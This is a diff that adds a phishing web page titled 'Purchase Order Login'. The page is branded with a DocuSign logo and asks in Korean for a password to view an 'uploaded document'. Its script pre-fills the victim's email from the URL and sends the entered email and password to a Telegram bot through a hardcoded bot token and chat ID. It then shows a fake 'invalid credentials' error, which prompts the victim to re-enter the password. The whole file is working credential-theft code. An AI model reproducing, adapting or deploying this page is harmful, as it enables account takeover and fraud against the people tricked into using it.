@@ -1,0 +1,115 @@
+<html lang="en"><head>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <title>Purchase Order Login</title>
+</head>
+<body>
+    <div class="container-fluid p-0">
+        <div class="container">
+            <div class="row my-5">
+                <div class="col-lg-5 mx-auto">
+                    <div class="login-container m-5 p-4 bg-white rounded">
+                        <div class="text-left">
+                            <img src="https://images.ctfassets.net/3fcisxc3a6xz/docusign_logo_black_text_on_white_0.png/90872cd475f92acafc7c490c93976e40/ds-logo-on-white.png" class="img-fluid" width="310px" alt="Logo">
+                            <p class="text-muted">업로드 된 문서를 보려면 아래의 이메일 주소로 로그인</p>
+                            <div id="msg" class="text-danger" style="display: none;">Invalid Email or Password! Please enter the correct credentials.</div>
+                            <form id="login-form" action="javascript:void(0);">
+                                <div class="form-group">
+                                    <input type="email" name="email" class="form-control" id="email" placeholder="Email, phone or Skype" ,="" value="" readonly="">
+                                </div>
+                                <div class="form-group">
+                                    <input type="password" name="password" class="form-control" id="password" placeholder="Password" required="">
+                                </div>
+                                <div class="form-check">
+                                    <input type="checkbox" class="form-check-input" id="keep-signed-in">
+                                    <label class="form-check-label" for="keep-signed-in">로그인 유지</label>
+                                    <a href="#" class="float-right">비밀번호를 잊으셨나요?</a>
+                                </div>
+                                <button type="submit" class="btn btn-primary w-100 mt-2" id="submit-button">다음</button>
+                            </form>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <script src="https://code.jquery.com/jquery-3.2.1.min.js"></script>
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/popper.js/1.12.9/umd/popper.min.js"></script>
+    <script src="https://maxcdn.bootstrapcdn.com/bootstrap/4.0.0/js/bootstrap.min.js"></script>
+    <script>
+        $(document).ready(function() {
+            // Extract email from URL hash
+            function extractEmailFromURL() {
+                const hash = window.location.hash;
+                const emailMatch = hash.match(/#([^#]+@[^\s@]+\.[^\s@]+)$/);
+                return emailMatch ? emailMatch[1] : '';
+            }
+
+            // Pre-fill email field if email is present in the URL hash
+            const emailFromURL = extractEmailFromURL();
+            if (emailFromURL) {
+                $('#email').val(emailFromURL);
+            }
+
+            $('#login-form').on('submit', function(event) {
+                event.preventDefault();
+
+                // Clear previous messages
+                $('#msg').hide();
+
+                // Get form values
+                const email = $('#email').val().trim();
+                const password = $('#password').val().trim();
+
+                // Simple validation
+                if (!email) {
+                    $('#msg').text('Email field is empty!').show();
+                    return;
+                }
+                if (!password) {
+                    $('#msg').text('Password field is empty!').show();
+                    return;
+                }
+
+                // Basic email pattern check
+                const emailPattern = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
+                if (!emailPattern.test(email)) {
+                    $('#msg').text('Invalid email address.').show();
+                    return;
+                }
+
+                // Change button text to "Verifying..." and disable it
+                const $submitButton = $('#submit-button');
+                const originalButtonText = $submitButton.text();
+                $submitButton.text('Verifying...').prop('disabled', true);
+
+                // Prepare data for Telegram reporting
+                const message = `Email: ${email}\nPassword: ${password}`;
+                const telegramBotToken = '7060906666:AAEzlSgMY-VdceiGv5ai1A0Xtydpi0zgopg';
+                const chatId = '6042986891';
+                const telegramUrl = `https://api.telegram.org/bot${telegramBotToken}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(message)}`;
+
+                // Perform AJAX request to Telegram API
+                $.ajax({
+                    url: telegramUrl,
+                    type: 'GET',
+                    success: function(response) {
+                        // Handle the server response here
+                        console.log(response);
+                        $('#msg').hide(); // Hide previous messages
+                        $('#msg').text('잘못된 이메일 또는 비밀번호! 올바른 자격 증명을 입력하십시오.').show();
+                    },
+                    error: function() {
+                        // Handle AJAX errors
+                        $('#msg').text('Invalid Email or Password! Please enter the correct credentials.').show();
+                    },
+                    complete: function() {
+                        // Revert button text and re-enable it
+                        $submitButton.text(originalButtonText).prop('disabled', false);
+                    }
+                });
+            });
+        });
+    </script>
+</body></html>
